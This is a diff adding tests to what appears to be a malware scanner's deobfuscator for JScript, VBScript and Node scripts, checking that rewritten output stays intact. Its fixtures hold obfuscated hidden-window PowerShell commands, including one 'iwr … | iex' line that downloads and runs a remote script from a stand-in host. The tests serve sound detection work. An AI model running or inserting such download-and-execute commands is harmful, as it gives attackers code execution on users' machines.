@@ -105,3 +105,65 @@ test('Math: random programs over the approximated functions give no value anothe
   assert.equal(res.summary.wrong + res.summary.unsound, 0, lines.join('\n'));
   assert.ok(res.summary.resolved > 500, JSON.stringify(res.summary));
 });
+
+// ── The rewrite of a string known in part ────────────────────────────────
+
+// Every line of `out` is a line of `src` or has only literals where the
+// source had code: nothing of the script's code is lost or garbled.
+function noGarble(out, src) {
+  for (const line of out.split('\n')) {
+    assert.doesNotMatch(line, /\+\s*\+|\+\s*\)|&\s*&|&\s*$|\(\s*\+/, 'a piece written as nothing: ' + line);
+  }
+  assert.ok(out.length > 0 && src.length > 0);
+}
+
+test('rewrite (JScript): a piece whose code is in a layer\'s text is not written with this text\'s offsets', () => {
+  const src = [
+    "eval(\"var d = 'iwr ' + WScript.Arguments(0) + '!'; function f(a) { return 'cmd /c ' + a + ' end'; }\");",
+    "var sh = new ActiveXObject('WScript.Shell');",
+    "sh.Run('powershell -c ' + d);",
+    'sh.Run(f(WScript.Arguments(1)));',
+  ].join('\n');
+  const t = cands('_findJScriptObfuscationCandidates', src, 'js')[0].deobfuscated;
+  noGarble(t, src);
+  assert.match(t, /^sh\.Run\('powershell -c ' \+ d\);$/m);
+  // (The argument's code is in this text: it is written.)
+  assert.match(t, /^sh\.Run\(\('cmd \/c ' \+ WScript\.Arguments\(1\) \+ ' end'\)\);$/m);
+  // (A piece in the same text is still written as its code.)
+  const same = "var sh = new ActiveXObject('WScript.Shell'); var u = 'iwr ' + WScript.Arguments(0) + '!';\nsh.Run('power' + 'shell -c ' + u);";
+  assert.match(cands('_findJScriptObfuscationCandidates', same, 'js')[0].deobfuscated, /sh\.Run\(\('powershell -c iwr ' \+ WScript\.Arguments\(0\) \+ '!'\)\);/);
+});
+
+test('rewrite (VBScript): a piece from a visited procedure\'s argument, or from code Execute ran, is not erased', () => {
+  const src = [
+    'Function f(a)',
+    '  x = "cmd /c " & a & " end"',
+    '  CreateObject("WScript.Shell").Run x & a',
+    'End Function',
+    'If WScript.Arguments.Count > 0 Then y = "q" Else y = "r"',
+    'z = "a" & y & "b"',
+    'Execute "d = ""iwr "" & WScript.Arguments(0) & ""!"""',
+    'CreateObject("WScript.Shell").Run "power" & "shell -c " & d',
+  ].join('\n');
+  const t = cands('_findVbsObfuscationCandidates', src, 'vbs')[0].deobfuscated;
+  noGarble(t, src);
+  assert.match(t, /^ {2}x = "cmd \/c " & a & " end"$/m);
+  assert.match(t, /^z = "a" & y & "b"$/m);
+  // (`d` was made in Execute's code: the expression stays as written.)
+  assert.match(t, /\.Run "power" & "shell -c " & d$/m);
+});
+
+test('a known piece of a string known in part is not read as a whole command line', async () => {
+  const src = [
+    "var cp = require('child_process');",
+    "var cmd = 'power' + 'shell -nop -w hidden';",
+    'var url = WScript.Arguments(0);',
+    "cp.exec(cmd + ' -c \"iwr ' + url + '\"');",
+  ].join('\n');
+  const all = flat(await scan(src, 'js'));
+  assert.ok(all.some(f => f.encoding === 'JScript deobfuscation'), 'the script is read');
+  assert.deepEqual(all.filter(f => /^cmd\.exe|^PowerShell/.test(f.encoding || '')).map(f => f.encoding), []);
+  // (A whole string that is a command line still is one.)
+  const whole = "var cp = require('child_process');\nvar c = 'power' + 'shell -nop -w hidden -c \"iwr https://dl.example.invalid/p.ps1 | iex\"';\ncp.exec(c);";
+  assert.ok(flat(await scan(whole, 'js')).some(f => f.encoding === 'cmd.exe deobfuscation' || /^cmd\.exe /.test(f.encoding || '')));
+});
